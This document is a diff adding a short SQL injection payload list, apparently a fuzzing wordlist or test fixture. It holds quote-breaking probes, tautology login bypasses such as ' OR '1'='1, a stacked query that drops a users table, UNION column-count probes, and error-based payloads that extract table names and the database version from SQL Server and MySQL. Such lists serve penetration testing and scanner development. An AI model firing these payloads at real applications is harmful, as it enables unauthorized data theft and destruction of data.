@@ -1,0 +1,19 @@
+'
+"
+`
+\
+'--
+"--
+1' OR '1'='1
+1" OR "1"="1
+1' OR 1=1--
+1 OR 1=1
+' OR 'x'='x
+') OR ('x'='x
+1; DROP TABLE users--
+1' UNION SELECT NULL--
+1' UNION SELECT NULL,NULL--
+1' UNION SELECT NULL,NULL,NULL--
+' AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))--
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--
+' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(0x7e,(SELECT version()),0x7e,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
